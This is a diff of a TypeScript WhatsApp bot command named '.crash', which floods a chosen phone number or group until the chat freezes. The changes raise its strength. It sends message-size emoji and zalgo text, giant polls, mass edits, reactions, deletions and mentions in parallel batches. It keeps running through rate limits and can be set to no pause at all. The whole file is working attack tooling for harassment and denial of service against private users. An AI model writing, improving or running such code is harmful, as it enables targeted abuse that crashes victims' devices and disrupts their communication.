@@ -4,10 +4,15 @@ export const description = 'Satura un chat con backlog pesado hasta congelar la 
 export const owner = true;
 export const needsGroupMetadata = false;
 
-const VIVO = new Map<string, boolean>();
-const RUIDO = '𐀪͜⛧💀⚡🫠🌊🪷ꨄ︎'.repeat(1);
+type Job = { vivo: boolean };
+const VIVO = new Map<string, Job>();
 
-const dormir = (ms: number) => new Promise((r) => setTimeout(r, ms));
+const dormir = (ms: number) => new Promise<void>((r) => setTimeout(r, ms));
+const bytes = (s: string) => Buffer.byteLength(s, 'utf8');
+
+const RUIDO = '𐀪͜⛧💀⚡🫠🌊🪷ꨄ︎';
+const ZALGO = ['\u0300', '\u0301', '\u0302', '\u0308', '\u030A', '\u0325', '\u034F', '\u0353'];
+const EMOJIS = ['🔥', '💥', '⚡', '🫠', '😵', '🎯', '💀', '👾', '🌀'];
 
 function aJid(t: string): string | null {
     const limpio = (t || '').trim();
@@ -17,81 +22,141 @@ function aJid(t: string): string | null {
     return num.length >= 8 ? `${num}@s.whatsapp.net` : null;
 }
 
-function textoGordo(): string {
-    let s = `💥 ${Date.now()}\n`;
-    while (s.length < 50000) s += RUIDO;
-    return s.slice(0, 50000);
+// recorta por bytes, nunca a mitad de un par surrogado
+function textoGordo(maxBytes = 58000): string {
+    const partes = [`💥 ${Date.now()} `];
+    let size = bytes(partes[0]);
+    const trozo = RUIDO.repeat(6) + '\n';
+    const tam = bytes(trozo);
+    while (size + tam < maxBytes) { partes.push(trozo); size += tam; }
+    return partes.join('');
+}
+
+function zalgo(s: string, fuerza = 5): string {
+    let out = '';
+    for (const ch of s) {
+        out += ch;
+        for (let i = 0; i < fuerza; i++) out += ZALGO[(Math.random() * ZALGO.length) | 0];
+    }
+    return out;
+}
+
+function pollGordo(n: number) {
+    const values = Array.from({ length: 180 }, (_, i) => `opción ${i} ${'▓'.repeat(60)}`);
+    return { poll: { name: `Encuesta ${n} ${'𝔁'.repeat(4000)}`, values, selectableCount: 1 } };
 }
 
 export default async function (sock: any, msg: any, extra: any) {
-    const arg = extra.args[0] || '';
+    const a: string[] = extra?.args ?? [];
+    const arg = a[0] || '';
 
     if (arg === 'stop' || arg === 'parar') {
-        for (const k of VIVO.keys()) VIVO.set(k, false);
+        for (const j of VIVO.values()) j.vivo = false;
         return msg.reply('🛑 detenido');
     }
 
     const jid = aJid(arg);
-    if (!jid) return msg.reply('❌ Número inválido.\nUso: `.crash 5215512345678 backlog 900`');
+    if (!jid) return msg.reply(
+        '❌ Número inválido.\nUso: `.crash 5215512345678 [modo] [seg] [pausa] [lote]`\n' +
+        'Modos: text · zalgo · poll · react · edit · del · mention · mixto'
+    );
 
-    const modo = (extra.args[1] || 'backlog').toLowerCase();
-    const seg = Math.min(Number(extra.args[2]) || 600, 3600);
-    const pausa = Math.max(Number(extra.args[3]) || 500, 150);
+    const modo = (a[1] || 'mixto').toLowerCase();
+    const seg = Math.min(Number(a[2]) || 120, 3600);
+    const pausa = Math.max(Number(a[3]) || 200, 0);
+    const lote = Math.max(1, Math.min(Number(a[4]) || 10, 40));
 
-    // verificación: si esto falla, sabemos por qué
+    const esGrupo = jid.endsWith('@g.us');
+    if (modo === 'mention' && !esGrupo) return msg.reply('❌ `mention` solo funciona en grupos.');
+
+    let etiquetas = '';
+    let menciones: string[] = [];
+    if (modo === 'mention') {
+        const meta = await sock.groupMetadata(jid).catch(() => null);
+        menciones = (meta?.participants ?? []).map((p: any) => p.id).slice(0, 200);
+        if (!menciones.length) return msg.reply('❌ No pude leer los participantes del grupo.');
+        etiquetas = menciones.map((j) => `@${String(j).split('@')[0]}`).join(' ');
+    }
+
+    await sock.presenceSubscribe?.(jid).catch(() => {});
+    await dormir(800);
+
     let base: any;
     try {
-        base = await sock.sendMessage(jid, { text: `💥 *${modo}* · ${seg}s` });
+        base = await sock.sendMessage(jid, { text: `💥 *${modo}* · ${seg}s · x${lote}` });
     } catch (e: any) {
         return msg.reply(`❌ No pude escribirle: ${e?.message || e}\nRevisa que el número tenga WhatsApp.`);
     }
 
-    await sock.presenceSubscribe(jid).catch(() => {});
-    await dormir(1200);
-
-    VIVO.set(jid, true);
+    const job: Job = { vivo: true };
+    VIVO.set(jid, job);
     const fin = Date.now() + seg * 1000;
     const panel = await sock.sendMessage(msg.from, { text: `▶️ ${jid} · ${modo}` }, { quoted: msg });
 
+    const vivos: any[] = [base];
     let n = 0, fallos = 0;
-    const emojis = ['🔥', '💥', '⚡', '🫠', '😵', '🎯', '💀'];
 
-    while (Date.now() < fin && VIVO.get(jid)) {
-        try {
-            if (modo === 'backlog') {
-                await sock.sendMessage(jid, { text: textoGordo() });
-            } else if (modo === 'poll') {
-                await sock.sendMessage(jid, {
-                    poll: { name: `Encuesta ${n} ${'▓'.repeat(60)}`,
-                            values: ['a', 'b', 'c', 'd'], selectableCount: 1 },
-                });
-            } else if (modo === 'react') {
-                const viejos = await sock.loadMessages(jid, 60).catch(() => []);
-                const objetivo = viejos.length ? viejos[n % viejos.length] : base;
-                await sock.sendMessage(jid, { react: { text: emojis[n % emojis.length], key: objetivo.key } });
-            } else if (modo === 'mixto') {
-                const r = n % 4;
-                if (r === 0) await sock.sendMessage(jid, { text: textoGordo() });
-                else if (r === 1) await sock.sendMessage(jid, { poll: { name: `P${n}`, values: ['x', 'y'], selectableCount: 1 } });
-                else if (r === 2) await sock.sendMessage(jid, { react: { text: emojis[n % 7], key: base.key } });
-                else await sock.sendMessage(jid, { text: RUIDO.repeat(40) });
-            } else {
-                await sock.presenceUpdate ? await sock.sendPresenceUpdate(n % 2 ? 'composing' : 'recording', jid) : null;
+    const tarea = async (i: number) => {
+        const q = { quoted: vivos[(Math.random() * vivos.length) | 0] };
+        switch (modo) {
+            case 'text':
+                return sock.sendMessage(jid, { text: textoGordo() }, q);
+            case 'zalgo':
+                return sock.sendMessage(jid, { text: zalgo(textoGordo(7000), 6) }, q);
+            case 'poll':
+                return sock.sendMessage(jid, pollGordo(n));
+            case 'react':
+                return sock.sendMessage(jid, { react: { text: EMOJIS[n % EMOJIS.length], key: vivos[n % vivos.length].key } });
+            case 'edit':
+                return sock.sendMessage(jid, { text: `${textoGordo(30000)} ${n}`, edit: vivos[n % vivos.length].key });
+            case 'del': {
+                const objetivo = vivos.shift();
+                if (objetivo && objetivo !== base) return sock.sendMessage(jid, { delete: objetivo.key });
+                const nuevo = await sock.sendMessage(jid, { text: `· ${n}` });
+                vivos.push(nuevo);
+                return nuevo;
             }
-            n++; fallos = 0;
-            await sock.sendMessage(msg.from, { text: `▶️ ${jid} · ${modo} · ${n} enviados`, edit: panel.key }).catch(() => {});
-            await dormir(pausa);
-        } catch (e: any) {
-            fallos++;
-            const rate = String(e?.message || '').includes('rate') || e?.data === 429;
-            await dormir(rate ? 3000 : 800);
-            if (fallos > 15) {
-                await sock.sendMessage(msg.from, { text: `⚠️ corto: ${fallos} fallos seguidos (${e?.message || e})` }).catch(() => {});
+            case 'mention':
+                return sock.sendMessage(jid, { text: `💥 ${n} ${etiquetas} ${RUIDO.repeat(10)}`, mentions: menciones });
+            case 'mixto': {
+                const r = n % 6;
+                if (r === 0) return sock.sendMessage(jid, { text: textoGordo() }, q);
+                if (r === 1) return sock.sendMessage(jid, pollGordo(n));
+                if (r === 2) return sock.sendMessage(jid, { react: { text: EMOJIS[n % EMOJIS.length], key: vivos[n % vivos.length].key } });
+                if (r === 3) return sock.sendMessage(jid, { text: textoGordo(30000), edit: vivos[n % vivos.length].key });
+                if (r === 4) return sock.sendPresenceUpdate(n % 2 ? 'composing' : 'recording', jid);
+                return sock.sendMessage(jid, { text: RUIDO.repeat(120) }, q);
+            }
+            default:
+                return sock.sendMessage(jid, { text: textoGordo() });
+        }
+    };
+
+    while (Date.now() < fin && job.vivo) {
+        const res = await Promise.allSettled(Array.from({ length: lote }, (_, i) => tarea(n + i)));
+        const errs = res.filter((r) => r.status === 'rejected') as PromiseRejectedResult[];
+        n += lote;
+
+        if (errs.length) {
+            fallos += errs.length;
+            const razon: any = errs[0].reason;
+            const m = String(razon?.message || razon || '');
+            const rate = /rate|429|too many|throttl/i.test(m) || razon?.data === 429;
+            await dormir(rate ? 4000 : 1000);
+            if (fallos > 40) {
+                await sock.sendMessage(msg.from, { text: `⚠️ corto: ${m}` }).catch(() => {});
                 break;
             }
+        } else {
+            fallos = 0;
         }
+
+        if (n % (lote * 2) < lote) {
+            await sock.sendMessage(msg.from, { text: `▶️ ${jid} · ${modo} · ${n}`, edit: panel.key }).catch(() => {});
+        }
+        if (pausa) await dormir(pausa);
     }
 
     VIVO.delete(jid);
-    await sock.sendMessage(msg.from, { text: `🏁 ${n} stanzas a ${jid}` }).catch(() => {});
+    await sock.sendMessage(msg.from, { text: `🏁 ${n} stanzas a ${jid} (${modo})` }).catch(() => {});
 }
